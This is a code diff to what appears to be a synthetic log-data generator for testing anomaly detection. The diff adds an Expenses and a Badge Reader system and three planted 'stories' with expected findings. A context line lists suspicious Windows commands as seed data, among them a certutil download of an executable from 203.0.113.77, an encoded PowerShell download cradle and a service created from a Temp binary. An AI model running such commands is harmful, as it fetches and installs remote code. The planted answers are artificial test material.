@@ -134,6 +134,21 @@ ROUTINE_COMMANDS = ("ping", "ipconfig", "nslookup", "tasklist", "systeminfo")
 SUSPICIOUS_COMMANDS = (("whoami", "/all"), ("net", "user /domain"), ("certutil", "-urlcache -f http://203.0.113.77/a.exe"),
                        ("powershell", "-enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA"), ("sc", "create updsvc binPath= C:\\\\Temp\\\\a.exe"))
 
+# Applications that appear for the first time late in the data (the "New systems" story). They send on the existing
+# application feed, as a newly onboarded system would.
+EXPENSES = SystemSpec(
+    name="Expenses", feed="FEED-APPS", generator="expenses-web", hosts=("exp-app-01",), site="London",
+    departments=tuple(DEPARTMENTS), pool_fraction=0.5, weekday_active=0.25, weekend_active=0.01,
+    actions=(
+        ActionMix("View", "ViewClaim", 3.0, "Document", _objects("Claim batch", 15)),
+        ActionMix("Create", "SubmitClaim", 1.0, "Object", _objects("Claim type", 6)),
+        ActionMix("Update", "ApproveClaim", 0.4, "Object", _objects("Claim type", 6)),
+        ActionMix("Export", "ExportClaims", 0.2, "Object", _objects("Claim report", 5)),
+    ))
+BADGE_READER = SystemSpec(
+    name="Badge Reader", feed="FEED-NET", generator="badge-gw", hosts=("badge-gw-01",), site="Manchester",
+    departments=("IT",), pool_fraction=0.0, weekday_active=0.0, weekend_active=0.0, actions=())
+
 FEED_DELAY_MEDIAN_S = {"FEED-APPS": 40.0, "FEED-IDP": 20.0, "FEED-NET": 30.0}
 
 
@@ -229,4 +244,31 @@ def stories(weeks: int = DEFAULT_WEEKS) -> list[Story]:
                    "account compromise."),
             expected_finding={"entity_dim": "user", "entity": "u0233", "action": "Authenticate", "measure": "count"},
             related=("u0233", "203.0.113.77")),
+        Story(
+            key="search_gone_quiet",
+            title="HR Portal stops sending Search events while its other events carry on",
+            start=week_day(last, 2, 14), end=week_day(last, 6, 24),
+            truth=("From 14:00 on the Wednesday HR Portal sent no Search events at all, though it normally sends about "
+                   "100 a day. View and Update events continued as normal, so the system and its feed look healthy: a "
+                   "release removed search logging. We cannot see searches, not nobody searching."),
+            expected_finding={"entity_dim": "system", "entity": "HR Portal", "action": "Search", "measure": "count"},
+            related=("HR Portal",)),
+        Story(
+            key="export_collapsed",
+            title="Payroll Export events fall to a tenth of normal",
+            start=week_day(last, 3, 0), end=week_day(last, 6, 24),
+            truth=("From the Thursday Payroll sends about one Export event in ten of its usual volume while View and "
+                   "Create are normal. A logging change is dropping most export records."),
+            expected_finding={"entity_dim": "system", "entity": "Payroll", "action": "Export", "measure": "count"},
+            related=("Payroll",)),
+        Story(
+            key="new_systems",
+            title="Two applications appear for the first time",
+            start=week_day(last - 1, 4, 9), end=week_day(last, 6, 24),
+            truth=("Expenses started sending events on the Friday of the week before last: View, Create, Update and "
+                   "Export from many users, a normal application going live. Badge Reader started on the Monday of the "
+                   "last week and sends only Authenticate events from a single device: a thin integration still being "
+                   "set up."),
+            expected_finding={"entity_dim": "system", "entity": "Expenses", "action": "*", "measure": "new_system"},
+            related=("Expenses", "Badge Reader")),
     ]
